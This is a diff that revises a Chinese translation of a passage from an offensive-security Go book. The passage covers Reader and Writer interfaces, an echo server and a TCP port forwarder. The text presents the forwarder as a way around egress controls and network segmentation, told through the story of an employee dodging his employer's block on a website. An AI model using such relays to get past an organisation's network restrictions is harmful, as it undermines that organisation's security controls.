-你可以对程序做些改进。首先，没有必要把扫描的每个端口发送到结果管道。满足要求的替代代码稍微复杂一点，因为使用额外的管道不只是为了追踪worker，而且通过确保所有收集结果的完成来防止出现竞争状况。因为这是介绍性的一章，所以我们故意省略了此内容。其次，你可能希望扫描器能够解析端口字符串，例如80,443,8080,21-25，就像可以传递给Nmap的字符串一样。如果要了解此实现，请参阅[http://github.com/blackhat-go/xplode。我们将其作为练习。](http://github.com/blackhat-go/xplode%E3%80%82%E6%88%91%E4%BB%AC%E5%B0%86%E5%85%B6%E4%BD%9C%E4%B8%BA%E7%BB%83%E4%B9%A0%E3%80%82)
+你可以对这个程序做几处改进。首先，你为每个被扫描的端口都向 `results` 通道发送了数据，而这并非必要。替代方案需要稍复杂一点的代码，它使用额外的通道，不仅用于跟踪 worker，还通过确保所有结果都收集完毕来防止竞争条件。由于这是入门性的一章，我们有意把它省略了；不过别担心！我们会在第 3 章介绍这种模式。其次，你可能希望扫描器能解析端口字符串，例如 `80,443,8080,21-25`，就像可以传给 Nmap 的那种。如果想看这方面的实现，请参阅 [https://github.com/blackhat-go/bhg/blob/master/ch-2/scanner-port-format/](https://github.com/blackhat-go/bhg/blob/master/ch-2/scanner-port-format/)。我们把它留作练习，供你探索。
 
-## 构建TCP代理
+## 构建 TCP 代理
 
-您可以使用Go的内置网络包来实现所有基于TCP的通信。上一节主要从客户端的角度着眼于使用net软件包，本节将使用它来创建TCP服务器和传输数据。通过构建必要的回显服务器（一个仅将给定响应回显给客户端的服务器）和随后两个更通用的程序（TCP端口转发器和重建Netcat的“开放安全漏洞”执行远程命令）来开始。
+使用 Go 内置的 `net` 包，可以实现所有基于 TCP 的通信。上一节主要从客户端的角度使用 `net` 包，本节将用它来创建 TCP 服务器并传输数据。我们首先构建必不可少的回显（echo）服务器，即只把收到的内容原样回送给客户端的服务器；随后是两个通用得多的程序：TCP 端口转发器，以及重新实现 Netcat 用于远程命令执行的“巨大的安全漏洞”。
 
-### 使用`io.Reader`和`io.Writer`
+### 使用 `io.Reader` 和 `io.Writer`
 
-要创建本节中的示例，无论使用的是TCP，HTTP，文件系统还是其他的任何方式，都要使用两个重要的类型：`io.Reader`和`io.Writer`，本质是输入/输出（I/O）任务。这两个类型是Go内置io包的一部分，是任何本地或网络数据传输的基石。在Go的文档中定义如下：
+要创建本节的示例，你需要用到两个重要的类型，它们对几乎所有输入/输出（I/O）任务都至关重要，无论你使用的是 TCP、HTTP、文件系统还是其他任何方式：`io.Reader` 和 `io.Writer`。这两个类型是 Go 内置 `io` 包的一部分，是任何本地或网络数据传输的基石。Go 的文档对它们的定义如下：
 
 ```go
 type Reader interface {
-    Read(p []byte) (n int, err error)
+	Read(p []byte) (n int, err error)
 }
+
 type Writer interface {
-    Write(p []byte) (n int, err error)
+	Write(p []byte) (n int, err error)
 }
 ```
 
-两种类型都定义为接口，这意味着它们不能直接实例化。每种类型包含一个导出函数的定义：`Reader` 和 `Writer`，如第1章所述，您可以将这些函数视为抽象方法，必须在一种类型上实现该方法才能将其视为`Reader`或`Writer`。例如，下面的类型实现了该方法，就可以用在任何接受Reader的地方：
+两个类型都定义为接口，这意味着它们不能被直接实例化。每个类型都包含一个导出函数的定义：`Read` 或 `Write`。如第 1 章所述，你可以把这些函数看作抽象方法，必须在某个类型上实现它们，该类型才能被视为 `Reader` 或 `Writer`。例如，下面这个刻意构造的类型满足了这一约定，可以用在任何接受 `Reader` 的地方：
 
 ```go
 type FooReader struct {}
+
 func (fooReader *FooReader) Read(p []byte) (int, error) {
-    // 从某地读数据
-     return len(dataReadFromSomewhere), nil
+	// Read some data from somewhere, anywhere.
+	return len(dataReadFromSomewhere), nil
 }
 ```
 
-同样的实现也适用于Writer接口：
+同样的思路也适用于 `Writer` 接口：
 
 ```go
 type FooWriter struct {}
+
 func (fooWriter *FooWriter) Write(p []byte) (int, error) {
-    // 往某地写数据
-    return len(dataWrittenSomewhere), nil
+	// Write data somewhere.
+	return len(dataWrittenSomewhere), nil
 }
 ```
 
-利用这些知识就可以创建一些半可用的东西：封装了stdin和stdout的自定义Reader和Writer。由于Go的os.Stdin和os.Stdout类型已经充当了Reader和Writer，所以代码有些故意为之，但是如果不时地重新造轮子，那么将不会学到任何知识，是吗？
+利用这些知识，我们来创建一个半实用的东西：封装了 stdin 和 stdout 的自定义 `Reader` 和 `Writer`。这段代码有些刻意，因为 Go 的 `os.Stdin` 和 `os.Stdout` 类型本身已经充当了 `Reader` 和 `Writer`，但如果你不时地重新造一次轮子，就什么也学不到，不是吗？
 
-代码2-9显示了完整的实现，并在下面进行了说明。
+清单 2-9 展示了完整的实现，后面附有说明。
 
 ```go
 package main
+
 import (
-    "fmt"
-    "log"
-    "os" 
+	"fmt"
+	"log"
+	"os"
 )
-// FooReader defines an io.Reader to read from stdin. 
+
+// FooReader defines an io.Reader to read from stdin.
 ❶ type FooReader struct{}
+
 // Read reads data from stdin.
 ❷ func (fooReader *FooReader) Read(b []byte) (int, error) {
-    fmt.Print("in > ")
-    return os.Stdin.Read(b)❸ 
+	fmt.Print("in > ")
+	return os.Stdin.Read(b)❸
 }
-// FooWriter defines an io.Writer to write to Stdout. 
+
+// FooWriter defines an io.Writer to write to Stdout.
 ❹ type FooWriter struct{}
+
 // Write writes data to Stdout.
 ❺ func (fooWriter *FooWriter) Write(b []byte) (int, error) {
-    fmt.Print("out> ")
-    return os.Stdout.Write(b) ❻ 
+	fmt.Print("out> ")
+	return os.Stdout.Write(b)❻
 }
+
 func main() {
-    // Instantiate reader and writer.
-    var (
-       reader FooReader
-       writer FooWriter
-    )
-    // Create buffer to hold input/output. {
-  ❼ input := make([]byte, 4096)
-    // Use reader to read input. 
-    s, err := reader.Read(input) ❽
-    if err != nil {
-        log.Fatalln("Unable to read data")
-    }
-    fmt.Printf("Read %d bytes from stdin\n", s)
-    // Use writer to write output. 
-    s, err = writer.Write(input) ❾
-    if err != nil {
-        log.Fatalln("Unable to write data")
-    }
-    fmt.Printf("Wrote %d bytes to stdout\n", s)
+	// Instantiate reader and writer.
+	var (
+		reader FooReader
+		writer FooWriter
+	)
+
+	// Create buffer to hold input/output.
+	❼ input := make([]byte, 4096)
+
+	// Use reader to read input.
+	s, err := reader.Read(input)❽
+	if err != nil {
+		log.Fatalln("Unable to read data")
+	}
+	fmt.Printf("Read %d bytes from stdin\n", s)
+
+	// Use writer to write output.
+	s, err = writer.Write(input)❾
+	if err != nil {
+		log.Fatalln("Unable to write data")
+	}
+	fmt.Printf("Wrote %d bytes to stdout\n", s)
 }
 ```
 
-代码 2-9: reader 和 writer 示例 ([https://github.com/blackhat-go/bhg/ch-2/io-example/main.go/](https://github.com/blackhat-go/bhg/ch-2/io-example/main.go/))
+*清单 2-9：reader 和 writer 的演示（[/ch-2/io-example/main.go](https://github.com/blackhat-go/bhg/blob/master/ch-2/io-example/main.go)）*
 
-首先定义了两个类型：FooReader 和 FooWriter。在FooReader 中实现了 Read([]byte) 函数，在 FooWriter 中实现了 Write([]byte) 函数。在该例中，这两个函数从 stdin 读和写到 stdout 。
+这段代码定义了两个自定义类型：`FooReader` ❶ 和 `FooWriter` ❹。在每个类型上，你都定义了具体的实现：为 `FooReader` 实现 `Read([]byte)` 函数 ❷，为 `FooWriter` 实现 `Write([]byte)` 函数 ❺。在这个例子中，两个函数都是从 stdin 读取 ❸，并写入 stdout ❻。
 
-注意到 FooReader 和 os.Stdin 的 Read 函数都返回数据长度和错误。数据本身被复制到函数的 byte 切片中。这和本节前面定义的 Reader 接口是一致的。main() 函数新建切片（命名为input），然后继续在 FooReader.Read([]byte) 和 FooReader.Write([]byte) 使用。
+注意，`FooReader` 和 `os.Stdin` 上的 `Read` 函数都返回数据长度和可能出现的错误。数据本身被复制到传给函数的字节切片中。这与本节前面给出的 `Reader` 接口原型定义一致。`main()` 函数创建了这个切片（命名为 `input`）❼，然后在对 `FooReader.Read([]byte)` ❽ 和 `FooWriter.Write([]byte)` ❾ 的调用中使用它。（译注：原书此处误写为 `FooReader.Write([]byte)`。）
 
-运行代码，结果如下：
+程序的一次示例运行结果如下：
 
 ```bash
 $ go run main.go
 in > hello world!!!
-Read 15 bytes from stdin out> hello world!!!
+Read 15 bytes from stdin
+out> hello world!!!
 Wrote 4096 bytes to stdout
 ```
 
-经常用到将数据从 Reader 复制到 Writer ，以至于Go的 io 包中内置了`Copy()`函数，这能大大简化 `main()`函数。函数原型如下：
+把数据从 `Reader` 复制到 `Writer` 是相当常见的模式，以至于 Go 的 `io` 包包含了一个 `Copy()` 函数，可用来简化 `main()` 函数。该函数的原型如下：
 
 ```go
 func Copy(dst io.Writer, src io.Reader) (written int64, error)
 ```
 
-使用此函数可以实现与之前相同的功能，用清单2-10中的代码替换main（）函数。
+这个便捷函数让你可以实现与之前相同的程序行为，只需用清单 2-10 的代码替换 `main()` 函数。
 
 ```go
 func main() {
-    var (
-        reader FooReader
-        writer FooWriter
-    )
-    if _, err := io.Copy(&writer, &reader)u; err != nil { 
-    log.Fatalln("Unable to read/write data")
-    } 
+	var (
+		reader FooReader
+		writer FooWriter
+	)
+
+	if _, err := io.Copy(&writer, &reader)❶; err != nil {
+		log.Fatalln("Unable to read/write data")
+	}
 }
 ```
 
-代码 2-10: 使用 io.Copy ([https://github.com/blackhat-go/ch-3/copy-example/main.go/](https://github.com/blackhat-go/ch-3/copy-example/main.go/))
+*清单 2-10：使用 `io.Copy`（[/ch-2/copy-example/main.go](https://github.com/blackhat-go/bhg/blob/master/ch-2/copy-example/main.go)）*
 
-注意，对 reader.Read([]byte) 和 writer.Write([] byte) 的显式调用已替换为对 io.Copy(writer, reader) 的调用。在函数内部，io.Copy(writer, reader) 调用 reader 的 Read([]byte) 函数时, 将会触发FooReader从stdin读取。 随后，io.Copy(writer, reader) 调用 write 的 Write([]byte) 函数，其实调用了 FooWriter 将数据写到 stdout 。本质上，io.Copy(writer, reader) 处理先读后写的过程是没有琐碎的细节的。
+注意，对 `reader.Read([]byte)` 和 `writer.Write([]byte)` 的显式调用，已经被对 `io.Copy(writer, reader)` 的一次调用 ❶ 取代。在内部，`io.Copy(writer, reader)` 会调用所提供 reader 的 `Read([]byte)` 函数，触发 `FooReader` 从 stdin 读取。随后，`io.Copy(writer, reader)` 调用所提供 writer 的 `Write([]byte)` 函数，也就是调用你的 `FooWriter`，由它把数据写入 stdout。本质上，`io.Copy(writer, reader)` 处理了先读后写的顺序过程，省去了所有琐碎的细节。
 
-本章节并不是介绍Go的 I/O 和接口的。Go的标准包中有很多这样的简便函数和自定义的读写。多数情况下，Go的标准包中都有常用函数的实现。在下一节中，我们将探讨如何将这些基础知识应用到TCP通信中，最终用所学来开发现实生活中可用的工具。
+这一介绍性的小节绝非对 Go 的 I/O 和接口的全面介绍。Go 的标准包中有许多便捷函数以及自定义的 reader 和 writer。在大多数情况下，Go 的标准包已经包含了完成最常见任务所需的全部基本实现。在下一节中，让我们探索如何把这些基础知识应用到 TCP 通信中，最终运用你所学的能力，开发出现实中可用的工具。
 
-### 创建Echo服务
+### 创建 Echo 服务器
 
-像多数语言那样，通过创建 echo 服务学习如何在 socket 中读写数据。为此，使用 Go 的流式网络连接 net.Conn ，前面创建端口扫描器时已经介绍过了。基于 Go 的规范，Conn 实现了 Reader 和 Writer 接口的 Read([]byte) 和 Write([]byte) 函数。因此， Conn 既有 Reader 又有 Writer 。逻辑上来说这是很有必要的，因为 TCP 连接是双向的，可以用于发送（写入）或接收（读取）数据。
+和大多数语言的惯例一样，你将从构建一个 echo 服务器开始，学习如何通过 socket 读写数据。为此，你将使用 `net.Conn`，即 Go 面向流的网络连接，我们在构建端口扫描器时已经介绍过它。根据 Go 对该数据类型的文档，`Conn` 实现了 `Reader` 和 `Writer` 接口所定义的 `Read([]byte)` 和 `Write([]byte)` 函数。因此，`Conn` 既是 `Reader` 又是 `Writer`（是的，这是可行的）。这在逻辑上说得通，因为 TCP 连接是双向的，既可以用来发送（写）数据，也可以用来接收（读）数据。
 
-创建 Conn 后，就可以通过TCP套接字发送和接收数据。然而， TCP 服务器不能建立连接；必须客户建立连接。Go中， 先使用 net.Listen(network, address string) 开启某个端口的 TCP 监听。一旦客户端连接，Accept() 方法创建并返回一个 Conn 对象，可以用来接收和发送数据。
+创建 `Conn` 实例之后，你就能通过 TCP socket 发送和接收数据。然而，TCP 服务器不能凭空制造连接，必须由客户端建立连接。在 Go 中，可以先使用 `net.Listen(network, address string)` 在特定端口上开启一个 TCP 监听器。一旦客户端连接，`Accept()` 方法就会创建并返回一个 `Conn` 对象，你可以用它来接收和发送数据。
 
-清单2-11展示了服务器实现的完整示例。为了清晰起见，我们在行内添加了注释。不必担心会不能读懂整个代码，因为我们会立即对其进行分解。
+清单 2-11 展示了服务器实现的完整示例。为了清晰起见，我们在代码中添加了行内注释。不必担心无法理解全部代码，因为我们马上就会逐段拆解。
 
 ```go
 package main
+
 import (
-    "log"
-    "net"
+	"io"
+	"log"
+	"net"
 )
+
 // echo is a handler function that simply echoes received data.
 func echo(conn net.Conn) {
-    defer conn.Close()
-    // Create a buffer to store received data.
-    b := make([]byte, 512)
-  ❶ for {
-        // Receive data via conn.Read into a buffer.  
-        size, err := conn.Read❷(b[0:])
-        if err == io.EOF {
-            log.Println("Client disconnected")
-break 
-        }
-        if err != nil {
-            log.Println("Unexpected error")
-            break
-        }
-        log.Printf("Received %d bytes: %s\n", size, string(b))
-        // Send data via conn.Write.
-        log.Println("Writing data")
-        if _, err := conn.Write❸(b[0:size]); err != nil {
-            log.Fatalln("Unable to write data")
-        }
-    } 
+	defer conn.Close()
+
+	// Create a buffer to store received data.
+	b := make([]byte, 512)
+	❶ for {
+		// Receive data via conn.Read into a buffer.
+		size, err := conn.Read❷(b[0:])
+		if err == io.EOF {
+			log.Println("Client disconnected")
+			break
+		}
+		if err != nil {
+			log.Println("Unexpected error")
+			break
+		}
+		log.Printf("Received %d bytes: %s", size, string(b))
+
+		// Send data via conn.Write.
+		log.Println("Writing data")
+		if _, err := conn.Write❸(b[0:size]); err != nil {
+			log.Fatalln("Unable to write data")
+		}
+	}
 }
+
 func main() {
-    // Bind to TCP port 20080 on all interfaces.
-  ❹ listener, err := net.Listen("tcp", ":20080")
-    if err != nil {
-        log.Fatalln("Unable to bind to port")
-    }
-    log.Println("Listening on 0.0.0.0:20080")
-  ❺ for {
-    // Wait for connection. Create net.Conn on connection established.
-  ❻ conn, err := listener.Accept()
-    log.Println("Received connection")
-    if err != nil {
-        log.Fatalln("Unable to accept connection")
-    }
-    // Handle the connection. Using goroutine for concurrency.
-  ❼ go echo(conn)
+	// Bind to TCP port 20080 on all interfaces.
+	❹ listener, err := net.Listen("tcp", ":20080")
+	if err != nil {
+		log.Fatalln("Unable to bind to port")
+	}
+	log.Println("Listening on 0.0.0.0:20080")
+	❺ for {
+		// Wait for connection. Create net.Conn on connection established.
+		❻ conn, err := listener.Accept()
+		log.Println("Received connection")
+		if err != nil {
+			log.Fatalln("Unable to accept connection")
+		}
+		// Handle the connection. Using goroutine for concurrency.
+		❼ go echo(conn)
+	}
+}
 ```
 
-代码 2-11: 基本的echo服务 ([https://gihub.com/blackhat-go/bhg/ch-2/echo-server/main.go/](https://gihub.com/blackhat-go/bhg/ch-2/echo-server/main.go/))
+*清单 2-11：基本的 echo 服务器（[/ch-2/echo-server/main.go](https://github.com/blackhat-go/bhg/blob/master/ch-2/echo-server/main.go)）*
 
-清单2-11首先定义了 echo(net.Conn) 函数，参数为 Conn 对象。充当执行所有必要 I/O 的连接处理器。函数含有一个死循环，使用 buffer 从连接中读写数据。数据被读入到变量 b 中，然后写回连接中。
+清单 2-11 首先定义了名为 `echo(net.Conn)` 的函数，它接收一个 `Conn` 实例作为参数。它充当连接处理器，执行所有必要的 I/O。该函数无限循环 ❶，使用缓冲区从连接中读 ❷ 数据并向连接写 ❸ 数据。数据被读入名为 `b` 的变量，随后又被写回连接。
 
-现在设置一个调用处理器的监听。如前所述，服务器无法建立连接，必须监听客户端进行连接。因此，监听器使用 net.Listen(network, address string) 监听 20080 端口的所有 tcp 连接。
+现在需要设置一个调用处理器的监听器。如前所述，服务器不能凭空制造连接，而必须监听客户端的连接。因此，使用 `net.Listen(network, address string)` 函数在所有接口上启动一个绑定到 20080 端口的 tcp 监听器 ❹。
 
-接下来，死循环确保服务器即使在收到连接后仍将继续监听连接。在循环中调用 listener.Accept() ，该函数阻塞执行直到等到客户端的连接。当客户端连接时，该函数返回一个 Conn 对象。回忆下本节前面的介绍，Conn 既是 Reader 又是 Writer（它实现了Read([]byte) 和 Write([]byte) 接口方法）。
+接下来，一个无限循环 ❺ 确保服务器在收到一个连接之后，仍会继续监听连接。在这个循环中，调用 `listener.Accept()` ❻，该函数会阻塞执行，等待客户端连接。当客户端连接时，该函数返回一个 `Conn` 实例。回想一下本节前面的讨论，`Conn` 既是 `Reader` 又是 `Writer`（它实现了 `Read([]byte)` 和 `Write([]byte)` 接口方法）。
 
-Conn 对象传递给 echo(net.Conn) 函数。调用以 go 关键字开头，使其成为并发调用，以便在等待处理函数完成前不会阻塞其他连接。对于简单的服务来说这样的用法可能有点过头，万一还有不清楚的话，就再涉及下来证明 Go 并发模式的简单些。此时，有了两个轻量的线程并发运行。
+随后，`Conn` 实例被传给 `echo(net.Conn)` 处理函数 ❼。这个调用以 `go` 关键字开头，使其成为并发调用，这样其他连接就不会因等待处理函数完成而被阻塞。对于这样简单的服务器，这可能有点大材小用，但我们再次这样写，是为了展示 Go 并发模式的简洁，以防你还没有体会到。此时，有两个轻量级线程在并发运行：
 
-- 主线程中的循环阻塞在 listener.Accept() 等待其他的连接
-- 处理器中的 goroutine ，在 echo(net.Conn) 函数中运行并处理数据。
+- 主线程回到循环，阻塞在 `listener.Accept()`，等待另一个连接。
+- 处理器 goroutine 的执行已转入 `echo(net.Conn)` 函数，继续运行并处理数据。
 
-下面显示了使用 Telnet 作为连接客户端的示例：
+下面是使用 Telnet 作为连接客户端的示例：
 
 ```bash
-$ telnet localhost 20080 
-Trying 127.0.0.1... 
-Connected to localhost. 
-Escape character is '^]'. 
-test of the echo server 
+$ telnet localhost 20080
+Trying 127.0.0.1...
+Connected to localhost.
+Escape character is '^]'.
+test of the echo server
 test of the echo server
 ```
 
-服务器生成下面的标准输出：
+服务器产生如下标准输出：
 
 ```bash
 $ go run main.go
 2020/01/01 06:22:09 Listening on 0.0.0.0:20080
 2020/01/01 06:22:14 Received connection
-2020/01/01 06:22:18 Received 25 bytes: test of the echo server 
+2020/01/01 06:22:18 Received 25 bytes: test of the echo server
 2020/01/01 06:22:18 Writing data
 ```
 
-新颖吧？服务器完全将客户端发送的内容又发送给客户端。多么有用和令人兴奋的例子！还运行了很长时间。
+革命性吧？一个把客户端发来的内容原封不动地回送给客户端的服务器。多么有用、多么令人兴奋的例子！生逢其时啊。
 
-### 通过创建带有缓冲的侦听器来改进代码
+### 通过创建带缓冲的监听器来改进代码
 
-清单2-11中的示例工作得很完美，但使用的相当低级的函数调用，缓冲区跟踪和迭代读/写。这是一个乏味且容易出错的过程。幸运的是，Go 中有其他的包可以简化该过程，并能降低代码的复杂度。那就是 bufio 包，封装了 Reader 和 Writer 来创建带有缓冲的 I/O 机制。更新后 echo(net.Conn) 函数在此有详细说明，更改的说明如下：
-
-```go
-func echo(conn net.Conn) {
-    defer conn.Close()
-
-  ❶ reader := bufio.NewReader(conn)
-    s, err := reader.ReadString('\n')❷ 
-    if err != nil {
-        log.Fatalln("Unable to read data")
-    }
-    log.Printf("Read %d bytes: %s", len(s), s)
-
-    log.Println("Writing data") 
-  ❸ writer := bufio.NewWriter(conn)
-    if _, err := writer.WriteString(s)❹; err != nil { 
-    log.Fatalln("Unable to write data")
-    }
-  ❺ writer.Flush()
-}
-```
-
-不再直接调用 Conn 对象的 Read([]byte) 和 Write([]byte) 函数；通过 NewReader(io.Reader) 和 NewWriter(io.Writer) 来初始化带缓冲的 Reader 和 Writer 替代。这两个调用均以现有的Reader和Writer作为参数（记住，Conn 类型实现了必要的函数，即被视为 Reader 又被视为 Writer ）。
-
-这两个带缓冲的实例都补充了读写字符串的函数。ReadString(byte) 带有分隔符用于读取多少字符，而 WriteString(byte) 将字符串写到 socket 。写完数据后需要 显示调用 writer .Flush() 冲刷所有的数据写入到底层的 writer （本例中是 Conn 实例）。
-
-尽管前面的示例通过使用带有缓冲的 I/O 简化了过程，但可以使用更方便的 Copy(Writer, Reader) 函数重构。回想该函数将目标Writer和源Reader作为输入，仅仅是从源复制到目标。
-
-本例中，将 conn 变量作为源和目标传递，因为是在建立的连接上回显内容：
+清单 2-11 中的示例运行得很好，但它依赖相当底层的函数调用、缓冲区跟踪和循环读写。这是一个相当乏味且容易出错的过程。幸运的是，Go 中还有其他的包可以简化这一过程，降低代码的复杂度。具体来说，就是 `bufio` 包，它封装了 `Reader` 和 `Writer`，创建出带缓冲的 I/O 机制。更新后的 `echo(net.Conn)` 函数详见下面的代码，改动的说明在其后：
 
 ```go
 func echo(conn net.Conn) {
-    defer conn.Close()
-    // Copy data from io.Reader to io.Writer via io.Copy().
-    if _, err := io.Copy(conn, conn); err != nil {
-        log.Fatalln("Unable to read/write data")
-    }
+	defer conn.Close()
+
+	❶ reader := bufio.NewReader(conn)
+	s, err := reader.ReadString('\n')❷
+	if err != nil {
+		log.Fatalln("Unable to read data")
+	}
+	log.Printf("Read %d bytes: %s", len(s), s)
+
+	log.Println("Writing data")
+	❸ writer := bufio.NewWriter(conn)
+	if _, err := writer.WriteString(s)❹; err != nil {
+		log.Fatalln("Unable to write data")
+	}
+	❺ writer.Flush()
 }
 ```
 
-已经探讨了 I/O 的基础知识，并将其应用于 TCP 服务。现在是时候继续学习更多有用的相关例子了。
+你不再直接对 `Conn` 实例调用 `Read([]byte)` 和 `Write([]byte)` 函数，而是通过 `NewReader(io.Reader)` ❶ 和 `NewWriter(io.Writer)` ❸ 初始化新的带缓冲的 `Reader` 和 `Writer`。这两个调用都接收一个现有的 `Reader` 和 `Writer` 作为参数（记住，`Conn` 类型实现了必要的函数，因此既可视为 `Reader` 又可视为 `Writer`）。
 
-### 代理TCP客户端
+这两个带缓冲的实例都包含用于读写字符串数据的配套函数。`ReadString(byte)` ❷ 接收一个分隔符字符，用来标示读到哪里为止，而 `WriteString(byte)` ❹ 把字符串写入 socket。写数据时，需要显式调用 `writer.Flush()` ❺，把所有数据冲刷写入底层的 writer（本例中是一个 `Conn` 实例）。
 
-有了坚实的基础，就可以利用到目前为止所学的知识创建一个简单的端口转发器，通过中介服务或主机代理连接。如本章前面所述，这对于尝试规避限制性出口控制或利用系统绕过网络分段很有用。
+尽管前面的示例通过使用带缓冲的 I/O 简化了过程，但你还可以把它重构为使用 `Copy(Writer, Reader)` 这个便捷函数。回想一下，该函数以目标 `Writer` 和源 `Reader` 作为输入，仅仅是把数据从源复制到目标。
 
-在设计代码之前，考虑个虚构但现实的问题：Joe 是表现不佳的员工，曾在ACME Inc.工作，担任业务分析师，由于他的建立中的一些水分，其收入可观。（他真的读过长春藤吗？乔，这是很不道德的。）乔的上进心不足和他对猫的热爱旗鼓相当，以至于乔在家里为猫安装了摄像头，并拥建了 joescatcam.website 网站，通过该网站，他可以远程监视猫的一切。但是，有一个问题：ACME 是 Joe 上司，他们不喜欢他占用昂贵的 ACME 带宽7x24小时传输猫的4K超高清视频，ACME 甚至禁止员工访问 Joe 的猫视频网站。
+在这个例子中，你把 `conn` 变量同时作为源和目标传入，因为要在已建立的连接上把内容回送回去：
 
-Joe 有个主意。 “如果我在我控制的基于Internet的系统上设置端口转发器，并且将所有流量从该主机重定向到 joescatcam.website ，该怎么办？” Joe 说到。Joe 第二天上班检查并确认他可以访问他的个人网站 joesproxy.com 。Joe 躲过了下午会议，前往咖啡店，并迅速为他的问题编写了解决方案。他将在 [http://joesproxy.com](http://joesproxy.com) 上收到的所有流量转发到 [http://joescatcam.website](http://joescatcam.website) 。
+```go
+func echo(conn net.Conn) {
+	defer conn.Close()
+	// Copy data from io.Reader to io.Writer via io.Copy().
+	if _, err := io.Copy(conn, conn); err != nil {
+		log.Fatalln("Unable to read/write data")
+	}
+}
+```
 
-他的运行 joesproxy.com 服务的代码在这：
+你已经探讨了 I/O 的基础知识，并把它应用到了 TCP 服务器上。现在是时候转向更实用、更贴近实际的例子了。
+
+### 代理 TCP 客户端
+
+有了扎实的基础，你就可以运用到目前为止学到的知识，创建一个简单的端口转发器，通过中间服务或主机代理连接。如本章前面所述，这对于规避限制性的出口控制，或利用某个系统绕过网络分段，都很有用。
+
+在给出代码之前，先考虑一个虚构但贴近现实的问题：乔（Joe）是个表现不佳的员工，在 ACME Inc. 担任业务分析师，靠着简历里的一点夸大拿着可观的薪水。（他真的上过常春藤盟校吗？乔，这可不太道德。）乔缺乏上进心，唯一能与之匹敌的是他对猫的热爱，以至于他在家里装了猫咪摄像头，并架设了网站 `joescatcam.website`，这样就能远程监视那些满身毛屑的毛球。但有一个问题：ACME 盯上乔了。他们不喜欢他 7x24 小时用 4K 超高清直播猫咪，占用宝贵的 ACME 网络带宽。ACME 甚至屏蔽了员工访问乔的猫咪摄像头网站。
+
+乔有了个主意。“如果我在自己控制的互联网主机上设置一个端口转发器，”乔说，“再强制把来自这台主机的所有流量重定向到 joescatcam.website 呢？”第二天上班时，乔确认了自己可以访问托管在 `joesproxy.com` 域名下的个人网站。乔翘掉了下午的会议，去了一家咖啡店，很快就为他的问题写出了解决方案。他将把 http://joesproxy.com 收到的所有流量转发到 [http://joescatcam.website](http://joescatcam.website)。
+
+下面是乔的代码，他在 `joesproxy.com` 服务器上运行它：
 
 ```go
 func handle(src net.Conn) {
-    dst, err := net.Dial("tcp", "joescatcam.website:80") ❶
-    if err != nil {
-        log.Fatalln("Unable to connect to our unreachable host")
-    }
-    defer dst.Close()
-    // Run in goroutine to prevent io.Copy from blocking 
-  ❷ go func() {
-        // Copy our source's output to the destination 
-        if _, err := io.Copy(dst, src)❸; err != nil {
-            log.Fatalln(err)
-        }
-    }()
-    // Copy our destination's output back to our source 
-    if _, err := io.Copy(src, dst)❹; err != nil {
-        log.Fatalln(err)
-    }
+	dst, err := net.Dial("tcp", "joescatcam.website:80")❶
+	if err != nil {
+		log.Fatalln("Unable to connect to our unreachable host")
+	}
+	defer dst.Close()
+	// Run in goroutine to prevent io.Copy from blocking
+	❷ go func() {
+		// Copy our source's output to the destination
+		if _, err := io.Copy(dst, src)❸; err != nil {
+			log.Fatalln(err)
+		}
+	}()
+	// Copy our destination's output back to our source
+	if _, err := io.Copy(src, dst)❹; err != nil {
+		log.Fatalln(err)
+	}
 }
+
 func main() {
-    // Listen on local port 80
-    listener, err := net.Listen("tcp", ":80")
-    if err != nil {
-        log.Fatalln("Unable to bind to port")
-    }
-    for {
-        conn, err := listener.Accept()
-        if err != nil {
-            log.Fatalln("Unable to accept connection")
-        }
-        go handle(conn)
-    }
+	// Listen on local port 80
+	listener, err := net.Listen("tcp", ":80")
+	if err != nil {
+		log.Fatalln("Unable to bind to port")
+	}
+	for {
+		conn, err := listener.Accept()
+		if err != nil {
+			log.Fatalln("Unable to accept connection")
+		}
+		go handle(conn)
+	}
 }
 ```
 
-首先检查 Joe 的 handle(net.Conn) 函数。Joe 连接到 joescatcam.website （回想一下，无法从 Joe 公司的站点直接访问这个主机）。Joe 然后两次使用 Copy(Writer, Reader) 。第一次确保将来连接到网站的数据复制到 joescatcam.website 连接中。第二次确保从 joescatcam.website 读到的数据写回到客户端的连接中。因为 Copy(Writer, Reader) 是个阻塞函数，一直阻塞到连接关闭。Joe 明智地在新的 goroutine 中封装了对 Copy(Writer, Reader) 的首次调用。这样确保继续执行 handle(net.Conn) 函数，并且可以调用第二个 Copy(Writer, Reader) 。
+先来看乔的 `handle(net.Conn)` 函数。乔连接到 `joescatcam.website` ❶（回想一下，这个无法访问的主机不能从乔公司的工作站直接访问）。然后，乔两次使用 `Copy(Writer, Reader)`。第一次 ❸ 确保来自入站连接的数据被复制到与 `joescatcam.website` 的连接中。第二次 ❹ 确保从 `joescatcam.website` 读到的数据被写回到连接进来的客户端的连接中。由于 `Copy(Writer, Reader)` 是阻塞函数，会一直阻塞执行直到网络连接关闭，乔明智地把对 `Copy(Writer, Reader)` 的第一次调用封装在一个新的 goroutine ❷ 中。这确保 `handle(net.Conn)` 函数内的执行得以继续，从而可以进行第二次 `Copy(Writer, Reader)` 调用。
 
-Joe 的代理监听在 80 端口，并转发连接到joescatcam.website 80 端口的流量。Joe，疯狂而浪费的家伙，确认他可以通过使用 curl 连接到 joesproxy.com 再转发到 joescatcam.website：
+乔的代理监听 80 端口，并把从连接收到的任何流量，与 `joescatcam.website` 的 80 端口之间相互转发。乔，那个疯狂又浪费的家伙，用 curl 连接，确认了他可以通过 `joesproxy.com` 连到 `joescatcam.website`：
 
 ```bash
-$ curl -i -X GET http://joesproxy.com 
+$ curl -i -X GET http://joesproxy.com
 HTTP/1.1 200 OK
 Date: Wed, 25 Nov 2020 19:51:54 GMT
-Server: Apache/2.4.18 (Ubuntu) 
-Last-Modified: Thu, 27 Jun 2019 15:30:43 GMT ETag: "6d-519594e7f2d25"
-Accept-Ranges: bytes 
-Content-Length: 109 
-Vary: Accept-Encoding 
-Content-Type: text/html 
+Server: Apache/2.4.18 (Ubuntu)
+Last-Modified: Thu, 27 Jun 2019 15:30:43 GMT
+ETag: "6d-519594e7f2d25"
+Accept-Ranges: bytes
+Content-Length: 109
+Vary: Accept-Encoding
+Content-Type: text/html
 --snip--
 ```
 
-至此，Joe 已经完成了。他实现了梦想，在看猫时浪费了 ACME 的时间和网络带宽。今天有猫了！
+至此，乔成功了。他过上了梦想中的生活，一边看猫，一边浪费着 ACME 付薪水的工作时间和网络带宽。今天，有猫看了！
 
-### 复制Netcat执行命令
